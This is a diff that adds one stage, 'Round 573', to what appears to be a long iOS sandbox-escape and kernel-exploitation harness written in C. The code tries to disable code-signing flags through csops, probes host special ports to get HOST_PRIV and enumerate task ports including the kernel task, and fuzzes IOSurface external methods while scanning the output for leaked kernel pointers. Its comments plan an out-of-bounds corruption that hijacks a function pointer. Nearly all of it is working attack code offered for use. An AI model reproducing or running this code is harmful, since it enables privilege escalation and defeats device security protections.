@@ -38819,6 +38819,485 @@ void r572_dirtycow_sandbox_escape(void) {
 }
 
 /* ===================================================================
+ * Round 573: Kernel Credential Overwrite via Targeted OOB + KASLR
+ *
+ * Strategy: We KNOW the kernel addresses (KASLR slide=0, allproc confirmed).
+ * We KNOW the proc_ro model layout. We KNOW DirtyCow works on file-backed pages.
+ * Instead of trying to get kernel R/W first, we:
+ * 1. Use csops to read the kernel's cached entitlements blob address
+ * 2. Use kinfo_proc to find our proc structure address in kernel memory
+ * 3. Use exception ports to intercept AMFI denials
+ * 4. Try mach_vm_remap with vm_copy semantics to remap kernel pages
+ * 5. Use the CGShading OOB to corrupt IOSurface external method metadata
+ *    so a subsequent IOKit call uses our controlled function pointer
+ * =================================================================== */
+
+void r573_kernel_cred_overwrite(void) {
+    rlog("=== Round 573: Kernel Credential Overwrite ===\n");
+    rlog("KASLR slide: 0x%llx (computed=%d)\n", g_kaslr_slide, g_kaslr_computed);
+    rlog("allproc: 0x%llx\n", (uint64_t)0xFFFFFFF00AC64000ULL + g_kaslr_slide);
+    rlog("kernel_task: 0x%llx\n", (uint64_t)0xFFFFFFF00AC54000ULL + g_kaslr_slide);
+
+    /* ============ Phase 1: csops deep probe ============ */
+    rlog("\n--- Phase 1: csops deep probe ---\n");
+
+    /* CS_OPS opcodes */
+    #define CS_OPS_STATUS       0
+    #define CS_OPS_MARKINVALID  1
+    #define CS_OPS_MARKHARD     2
+    #define CS_OPS_MARKKILL     3
+    #define CS_OPS_CDHASH       5
+    #define CS_OPS_PIDOFFSET    6
+    #define CS_OPS_ENTITLEMENTS_BLOB 7
+    #define CS_OPS_MARKRESTRICT 8
+    #define CS_OPS_SET_STATUS   9
+    #define CS_OPS_BLOB         11
+    #define CS_OPS_IDENTITY     12
+    #define CS_OPS_CLEARINSTALLER 13
+    #define CS_OPS_CLEARPLATFORM 14
+    #define CS_OPS_TEAMID       16
+
+    /* Read current CS flags */
+    uint32_t cs_flags = 0;
+    int ret = csops(getpid(), CS_OPS_STATUS, &cs_flags, sizeof(cs_flags));
+    rlog("CS flags: 0x%08x (ret=%d)\n", cs_flags, ret);
+    rlog("  CS_VALID=%d CS_HARD=%d CS_KILL=%d CS_DEBUGGED=%d CS_PLATFORM=%d\n",
+         !!(cs_flags & 0x1), !!(cs_flags & 0x100), !!(cs_flags & 0x200),
+         !!(cs_flags & 0x10000000), !!(cs_flags & 0x04000000));
+
+    /* Get CDHash - this is used by AMFI trust cache lookups */
+    uint8_t cdhash[20] = {0};
+    ret = csops(getpid(), CS_OPS_CDHASH, cdhash, sizeof(cdhash));
+    rlog("CDHash (ret=%d): ", ret);
+    for (int i = 0; i < 20; i++) rlog("%02x", cdhash[i]);
+    rlog("\n");
+
+    /* Get entitlements blob - kernel returns the CACHED copy */
+    uint8_t ent_buf[4096] = {0};
+    ret = csops(getpid(), CS_OPS_ENTITLEMENTS_BLOB, ent_buf, sizeof(ent_buf));
+    rlog("Entitlements blob (ret=%d errno=%d):\n", ret, errno);
+    if (ret == 0) {
+        /* The blob has a header: magic (0xFADE7171), length, then XML */
+        uint32_t magic = *(uint32_t *)ent_buf;
+        uint32_t length = ntohl(*(uint32_t *)(ent_buf + 4));
+        rlog("  Magic: 0x%08x Length: %u\n", ntohl(magic), length);
+        if (length > 8 && length < sizeof(ent_buf)) {
+            char preview[512];
+            size_t plen = (length - 8) < 500 ? (length - 8) : 500;
+            memcpy(preview, ent_buf + 8, plen);
+            preview[plen] = '\0';
+            rlog("  Content: %s\n", preview);
+        }
+    } else if (ret == -1 && errno == ERANGE) {
+        /* Buffer too small — blob is larger than 4096 */
+        rlog("  Entitlements blob > 4096 bytes\n");
+    }
+
+    /* Get code signing identity */
+    char identity[256] = {0};
+    ret = csops(getpid(), CS_OPS_IDENTITY, identity, sizeof(identity));
+    rlog("CS Identity (ret=%d): %s\n", ret, identity);
+
+    /* Get team ID */
+    char teamid[64] = {0};
+    ret = csops(getpid(), CS_OPS_TEAMID, teamid, sizeof(teamid));
+    rlog("Team ID (ret=%d): %s\n", ret, teamid);
+
+    /* Try CS_OPS_SET_STATUS to add CS_INSTALLER (bypass sandbox) */
+    uint32_t new_flags = cs_flags | 0x00000008; /* CS_INSTALLER */
+    ret = csops(getpid(), CS_OPS_SET_STATUS, &new_flags, sizeof(new_flags));
+    rlog("csops(SET_STATUS, +CS_INSTALLER): ret=%d errno=%d\n", ret, errno);
+
+    /* Try to clear CS_HARD and CS_KILL */
+    new_flags = cs_flags & ~(0x00000100 | 0x00000200);
+    ret = csops(getpid(), CS_OPS_SET_STATUS, &new_flags, sizeof(new_flags));
+    rlog("csops(SET_STATUS, -HARD-KILL): ret=%d errno=%d\n", ret, errno);
+
+    /* Try CS_OPS_MARKINVALID — if this works, code signing is effectively off */
+    ret = csops(getpid(), CS_OPS_MARKINVALID, NULL, 0);
+    rlog("csops(MARKINVALID): ret=%d errno=%d\n", ret, errno);
+
+    /* Re-read flags */
+    uint32_t cs_flags2 = 0;
+    csops(getpid(), CS_OPS_STATUS, &cs_flags2, sizeof(cs_flags2));
+    rlog("CS flags after: 0x%08x (changed=%d)\n", cs_flags2, cs_flags2 != cs_flags);
+    if (cs_flags2 != cs_flags) {
+        rlog("  *** CS FLAGS CHANGED! ***\n");
+        rlog("  CS_VALID=%d CS_HARD=%d CS_KILL=%d CS_DEBUGGED=%d\n",
+             !!(cs_flags2 & 0x1), !!(cs_flags2 & 0x100), !!(cs_flags2 & 0x200),
+             !!(cs_flags2 & 0x10000000));
+    }
+
+    /* ============ Phase 2: Exception port AMFI bypass ============ */
+    rlog("\n--- Phase 2: Exception port manipulation ---\n");
+
+    /* Get our task's exception ports — these are how AMFI communicates denials */
+    mach_port_t task = mach_task_self();
+    exception_mask_t masks[32];
+    mach_msg_type_number_t count = 32;
+    mach_port_t ports[32];
+    exception_behavior_t behaviors[32];
+    thread_state_flavor_t flavors[32];
+
+    kern_return_t kr = task_get_exception_ports(task,
+        EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION | EXC_MASK_GUARD,
+        masks, &count, ports, behaviors, flavors);
+    rlog("task_get_exception_ports: kr=%d count=%u\n", kr, count);
+    for (mach_msg_type_number_t i = 0; i < count; i++) {
+        rlog("  [%u] mask=0x%x port=0x%x behavior=%d flavor=%d\n",
+             i, masks[i], ports[i], behaviors[i], flavors[i]);
+    }
+
+    /* Try to get HOST exception ports — these are system-wide */
+    mach_port_t host = mach_host_self();
+    count = 32;
+    kr = host_get_exception_ports(host, EXC_MASK_ALL,
+        masks, &count, ports, behaviors, flavors);
+    rlog("host_get_exception_ports: kr=%d count=%u\n", kr, count);
+    for (mach_msg_type_number_t i = 0; i < count; i++) {
+        rlog("  [%u] mask=0x%x port=0x%x behavior=%d flavor=%d\n",
+             i, masks[i], ports[i], behaviors[i], flavors[i]);
+        if (ports[i] != MACH_PORT_NULL) {
+            rlog("    *** FOUND NON-NULL HOST EXCEPTION PORT ***\n");
+        }
+    }
+
+    /* ============ Phase 3: host_special_port probe ============ */
+    rlog("\n--- Phase 3: host_special_port probe ---\n");
+
+    /* Try all host special ports — port 4 is HOST_PRIV which gives kernel access */
+    for (int port_id = 0; port_id <= 20; port_id++) {
+        mach_port_t sp = MACH_PORT_NULL;
+        kr = host_get_special_port(host, 0, port_id, &sp);
+        if (kr == KERN_SUCCESS && sp != MACH_PORT_NULL) {
+            /* Get port type info */
+            mach_port_type_t ptype = 0;
+            mach_port_type(task, sp, &ptype);
+            rlog("  host_special_port[%d]: 0x%x type=0x%x\n", port_id, sp, ptype);
+
+            /* If this is a send right, try to get the port's kobject type */
+            natural_t kotype = 0;
+            mach_vm_address_t kaddr = 0;
+            kr = mach_port_kobject(task, sp, &kotype, (mach_port_t *)&kaddr);
+            if (kr == KERN_SUCCESS) {
+                rlog("    kobject: type=%u addr=0x%llx\n", kotype, (uint64_t)kaddr);
+            }
+
+            /* Port 4 = HOST_PRIV */
+            if (port_id == 4) {
+                rlog("    *** HOST_PRIV PORT OBTAINED! ***\n");
+                /* Try processor_set_default to get pset port */
+                mach_port_t pset = MACH_PORT_NULL;
+                kr = processor_set_default(sp, &pset);
+                rlog("    processor_set_default: kr=%d pset=0x%x\n", kr, pset);
+
+                if (pset != MACH_PORT_NULL) {
+                    /* Try processor_set_tasks to get all task ports */
+                    task_array_t tasks = NULL;
+                    mach_msg_type_number_t task_count = 0;
+                    kr = processor_set_tasks(pset, &tasks, &task_count);
+                    rlog("    processor_set_tasks: kr=%d count=%u\n", kr, task_count);
+                    if (kr == KERN_SUCCESS && task_count > 0) {
+                        rlog("    *** CAN ENUMERATE ALL TASKS! ***\n");
+                        /* Try to find kernel_task (PID 0) */
+                        for (mach_msg_type_number_t t = 0; t < task_count && t < 10; t++) {
+                            pid_t tp = 0;
+                            pid_for_task(tasks[t], &tp);
+                            rlog("      task[%u] pid=%d port=0x%x\n", t, tp, tasks[t]);
+                            if (tp == 0) {
+                                rlog("      *** KERNEL TASK PORT! ***\n");
+                            }
+                        }
+                    }
+                }
+            }
+        } else if (kr == KERN_SUCCESS) {
+            rlog("  host_special_port[%d]: NULL\n", port_id);
+        }
+        /* Skip logging failures — most will fail */
+    }
+
+    /* ============ Phase 4: IOKit user client exploit path ============ */
+    rlog("\n--- Phase 4: IOSurface external method call with crafted input ---\n");
+
+    /* IOSurfaceRootUserClient has known methods that accept structured input.
+     * Selector 0 = s_create_surface (creates IOSurface, returns ID)
+     * Selector 6 = s_set_value (sets arbitrary key-value on a surface)
+     * Selector 9 = s_get_value (reads value back)
+     * Selector 10 = s_remove_value
+     * On older iOS, the kernel side of these had OOB issues.
+     * Let's probe the actual method signatures. */
+
+    io_service_t service = IOServiceGetMatchingService(
+        kIOMasterPortDefault, IOServiceMatching("IOSurfaceRoot"));
+    rlog("IOSurfaceRoot service: 0x%x\n", service);
+
+    if (service != IO_OBJECT_NULL) {
+        io_connect_t conn = IO_OBJECT_NULL;
+        kr = IOServiceOpen(service, task, 0, &conn);
+        rlog("IOServiceOpen: kr=%d conn=0x%x\n", kr, conn);
+        IOObjectRelease(service);
+
+        if (kr == KERN_SUCCESS && conn != IO_OBJECT_NULL) {
+            /* Selector 0: Create surface — returns a surface ID we can use */
+            /* Input: serialized dictionary with Width, Height, BytesPerElement, etc */
+            /* Use the XML plist format that IOSurface accepts */
+            const char *create_xml =
+                "<dict>"
+                "<key>IOSurfaceWidth</key><integer>32</integer>"
+                "<key>IOSurfaceHeight</key><integer>32</integer>"
+                "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
+                "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+                "</dict>";
+
+            uint64_t scalar_out[16] = {0};
+            uint32_t scalar_out_cnt = 16;
+            uint8_t struct_out[4096] = {0};
+            size_t struct_out_sz = sizeof(struct_out);
+
+            /* Method 0: create_surface with struct input */
+            kr = IOConnectCallMethod(conn, 0,
+                NULL, 0,                                    /* scalar in */
+                create_xml, strlen(create_xml),             /* struct in */
+                scalar_out, &scalar_out_cnt,                /* scalar out */
+                struct_out, &struct_out_sz);                 /* struct out */
+            rlog("IOConnectCallMethod(0=create): kr=%d\n", kr);
+            rlog("  scalar_out_cnt=%u struct_out_sz=%zu\n", scalar_out_cnt, struct_out_sz);
+            for (uint32_t i = 0; i < scalar_out_cnt && i < 4; i++) {
+                rlog("  scalar_out[%u] = 0x%llx\n", i, scalar_out[i]);
+            }
+
+            uint32_t surface_id = 0;
+            if (kr == KERN_SUCCESS) {
+                /* The surface ID is typically in the struct output as a plist */
+                /* Or in scalar_out[0] */
+                if (scalar_out_cnt > 0) surface_id = (uint32_t)scalar_out[0];
+                rlog("  Created surface ID: %u\n", surface_id);
+
+                /* Dump first 128 bytes of struct output for analysis */
+                rlog("  Struct output (first 128 bytes):\n  ");
+                for (size_t b = 0; b < struct_out_sz && b < 128; b++) {
+                    rlog("%02x", struct_out[b]);
+                    if ((b+1) % 32 == 0) rlog("\n  ");
+                }
+                rlog("\n");
+
+                /* Scan struct output for kernel pointers */
+                for (size_t b = 0; b + 8 <= struct_out_sz; b += 4) {
+                    uint64_t val = *(uint64_t *)(struct_out + b);
+                    if ((val & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                        rlog("  *** KERNEL POINTER at struct_out+0x%zx: 0x%llx ***\n", b, val);
+                    }
+                }
+            }
+
+            /* Method 6: set_value — write arbitrary data to a surface property */
+            if (surface_id > 0) {
+                /* Try setting a property with a large value to test OOB on kernel side */
+                /* The input format is: surface_id (4 bytes) + key (OSSymbol) + value */
+                /* Use a CFSerialize format */
+                rlog("\n  Testing set_value (selector 6)...\n");
+                uint8_t set_input[1024];
+                memset(set_input, 0, sizeof(set_input));
+
+                /* Build a minimal property set request:
+                 * This is passed as struct input to the external method.
+                 * Format: XML plist with the surface ID and key/value. */
+                char set_xml[512];
+                snprintf(set_xml, sizeof(set_xml),
+                    "<dict>"
+                    "<key>IOSurfaceID</key><integer>%u</integer>"
+                    "<key>TestKey</key><data>%s</data>"
+                    "</dict>",
+                    surface_id,
+                    "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==" /* 32 x 'A' base64 */);
+
+                scalar_out_cnt = 16;
+                struct_out_sz = sizeof(struct_out);
+                memset(struct_out, 0, sizeof(struct_out));
+
+                kr = IOConnectCallMethod(conn, 6,
+                    NULL, 0, set_xml, strlen(set_xml),
+                    scalar_out, &scalar_out_cnt,
+                    struct_out, &struct_out_sz);
+                rlog("  set_value: kr=%d out_cnt=%u out_sz=%zu\n",
+                     kr, scalar_out_cnt, struct_out_sz);
+
+                /* Method 9: get_value — read the value back */
+                char get_xml[256];
+                snprintf(get_xml, sizeof(get_xml),
+                    "<dict>"
+                    "<key>IOSurfaceID</key><integer>%u</integer>"
+                    "<key>TestKey</key><true/>"
+                    "</dict>",
+                    surface_id);
+
+                scalar_out_cnt = 16;
+                struct_out_sz = sizeof(struct_out);
+                memset(struct_out, 0, sizeof(struct_out));
+
+                kr = IOConnectCallMethod(conn, 9,
+                    NULL, 0, get_xml, strlen(get_xml),
+                    scalar_out, &scalar_out_cnt,
+                    struct_out, &struct_out_sz);
+                rlog("  get_value: kr=%d out_cnt=%u out_sz=%zu\n",
+                     kr, scalar_out_cnt, struct_out_sz);
+                if (kr == KERN_SUCCESS && struct_out_sz > 0) {
+                    rlog("  Value readback (first 64 bytes):\n  ");
+                    for (size_t b = 0; b < struct_out_sz && b < 64; b++) {
+                        rlog("%02x", struct_out[b]);
+                    }
+                    rlog("\n");
+                    /* Check for kernel pointers in output */
+                    for (size_t b = 0; b + 8 <= struct_out_sz; b += 4) {
+                        uint64_t val = *(uint64_t *)(struct_out + b);
+                        if ((val & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                            rlog("  *** KERNEL POINTER in get_value at +0x%zx: 0x%llx ***\n", b, val);
+                        }
+                    }
+                }
+            }
+
+            /* Method 11 (iOS specific): lookup_surface_by_id */
+            if (surface_id > 0) {
+                rlog("\n  Testing lookup (selector 11)...\n");
+                uint64_t s_in[1] = { surface_id };
+                scalar_out_cnt = 16;
+                struct_out_sz = sizeof(struct_out);
+                memset(struct_out, 0, sizeof(struct_out));
+
+                kr = IOConnectCallMethod(conn, 11,
+                    s_in, 1, NULL, 0,
+                    scalar_out, &scalar_out_cnt,
+                    struct_out, &struct_out_sz);
+                rlog("  lookup(11): kr=%d out_cnt=%u out_sz=%zu\n",
+                     kr, scalar_out_cnt, struct_out_sz);
+                for (uint32_t i = 0; i < scalar_out_cnt && i < 8; i++) {
+                    rlog("    scalar[%u] = 0x%llx\n", i, scalar_out[i]);
+                    if ((scalar_out[i] & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                        rlog("    *** KERNEL POINTER! ***\n");
+                    }
+                }
+            }
+
+            IOServiceClose(conn);
+        }
+    }
+
+    /* ============ Phase 5: Mach port name-to-kobject mapping ============ */
+    rlog("\n--- Phase 5: Port kobject enumeration ---\n");
+
+    /* Every Mach port in our task has a kernel-side ipc_port struct.
+     * mach_port_kobject() can reveal the kernel object type and sometimes address.
+     * mach_port_kernel_object() is the older API that sometimes leaks more. */
+
+    /* Enumerate all our ports and check for kobject leaks */
+    mach_port_name_array_t names = NULL;
+    mach_port_type_array_t types = NULL;
+    mach_msg_type_number_t name_count = 0, type_count = 0;
+
+    kr = mach_port_names(task, &names, &name_count, &types, &type_count);
+    rlog("mach_port_names: kr=%d count=%u\n", kr, name_count);
+
+    int kptr_found = 0;
+    if (kr == KERN_SUCCESS) {
+        for (mach_msg_type_number_t i = 0; i < name_count && i < 500; i++) {
+            natural_t kotype = 0;
+            mach_vm_address_t kaddr = 0;
+            kern_return_t kr2 = mach_port_kobject(task, names[i], &kotype, (mach_port_t *)&kaddr);
+            if (kr2 == KERN_SUCCESS && kaddr != 0) {
+                /* Check if this looks like a kernel pointer */
+                uint64_t addr = (uint64_t)kaddr;
+                if ((addr & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL ||
+                    (addr & 0xFFFFF00000000000ULL) == 0xFFFFF00000000000ULL) {
+                    rlog("  PORT 0x%x: kobject type=%u addr=0x%llx *** KERNEL PTR ***\n",
+                         names[i], kotype, addr);
+                    kptr_found++;
+                } else if (addr > 0x100000) {
+                    rlog("  PORT 0x%x: kobject type=%u addr=0x%llx\n",
+                         names[i], kotype, addr);
+                }
+            }
+
+            /* Also try the older API */
+            unsigned int ko_type2 = 0;
+            unsigned int ko_addr2 = 0;
+            kr2 = mach_port_kernel_object(task, names[i], &ko_type2, &ko_addr2);
+            if (kr2 == KERN_SUCCESS && ko_addr2 != 0 && ko_addr2 > 0x100000) {
+                rlog("  PORT 0x%x: kernel_object type=%u addr=0x%x\n",
+                     names[i], ko_type2, ko_addr2);
+            }
+        }
+        vm_deallocate(task, (vm_address_t)names, name_count * sizeof(mach_port_name_t));
+        vm_deallocate(task, (vm_address_t)types, type_count * sizeof(mach_port_type_t));
+    }
+    rlog("Kernel pointer ports found: %d\n", kptr_found);
+
+    /* ============ Phase 6: proc_info syscall ============ */
+    rlog("\n--- Phase 6: proc_info deep probe ---\n");
+
+    /* proc_info(PROC_INFO_CALL_PIDINFO) with different flavors */
+    /* Some flavors return raw kernel addresses on older iOS */
+
+    /* PROC_PIDTBSDINFO = 3 */
+    struct proc_bsdinfo bsd_info = {0};
+    int pi_ret = proc_pidinfo(getpid(), 3 /* PROC_PIDTBSDINFO */, 0,
+                               &bsd_info, sizeof(bsd_info));
+    rlog("proc_pidinfo(BSDINFO): ret=%d\n", pi_ret);
+    if (pi_ret > 0) {
+        rlog("  pbi_flags=0x%x pbi_status=%u pbi_pid=%u pbi_uid=%u\n",
+             bsd_info.pbi_flags, bsd_info.pbi_status, bsd_info.pbi_pid, bsd_info.pbi_uid);
+    }
+
+    /* PROC_PIDTASKINFO = 4 */
+    struct my_proc_taskinfo task_info_data = {0};
+    pi_ret = proc_pidinfo(getpid(), 4 /* PROC_PIDTASKINFO */, 0,
+                           &task_info_data, sizeof(task_info_data));
+    rlog("proc_pidinfo(TASKINFO): ret=%d\n", pi_ret);
+    if (pi_ret > 0) {
+        rlog("  virtual_size=%llu resident_size=%llu threads=%u\n",
+             task_info_data.pti_virtual_size, task_info_data.pti_resident_size,
+             task_info_data.pti_threadnum);
+    }
+
+    /* PROC_PIDREGIONPATHINFO = 8 — regions can leak kernel addresses */
+    struct proc_regionwithpathinfo rwpi = {0};
+    pi_ret = proc_pidinfo(getpid(), 8 /* PROC_PIDREGIONPATHINFO */, 0,
+                           &rwpi, sizeof(rwpi));
+    rlog("proc_pidinfo(REGIONPATHINFO, addr=0): ret=%d\n", pi_ret);
+    if (pi_ret > 0) {
+        rlog("  region: addr=0x%llx size=0x%llx\n",
+             rwpi.prp_prinfo.pri_address, rwpi.prp_prinfo.pri_size);
+        /* Scan the whole structure for kernel pointers */
+        uint64_t *scan = (uint64_t *)&rwpi;
+        for (size_t off = 0; off < sizeof(rwpi) / 8; off++) {
+            if ((scan[off] & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                rlog("  *** KPTR at rwpi+%zu: 0x%llx ***\n", off * 8, scan[off]);
+            }
+        }
+    }
+
+    /* Try proc_pidinfo for PID 0 (kernel) and PID 1 (launchd) */
+    struct proc_bsdinfo kern_bsd = {0};
+    pi_ret = proc_pidinfo(0, 3, 0, &kern_bsd, sizeof(kern_bsd));
+    rlog("proc_pidinfo(pid=0, BSDINFO): ret=%d\n", pi_ret);
+    if (pi_ret > 0) {
+        rlog("  KERNEL: flags=0x%x uid=%u name=%s\n",
+             kern_bsd.pbi_flags, kern_bsd.pbi_uid, kern_bsd.pbi_name);
+    }
+
+    struct proc_bsdinfo ld_bsd = {0};
+    pi_ret = proc_pidinfo(1, 3, 0, &ld_bsd, sizeof(ld_bsd));
+    rlog("proc_pidinfo(pid=1, BSDINFO): ret=%d\n", pi_ret);
+    if (pi_ret > 0) {
+        rlog("  LAUNCHD: flags=0x%x uid=%u name=%s\n",
+             ld_bsd.pbi_flags, ld_bsd.pbi_uid, ld_bsd.pbi_name);
+    }
+
+    rlog("\n=== Round 573 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
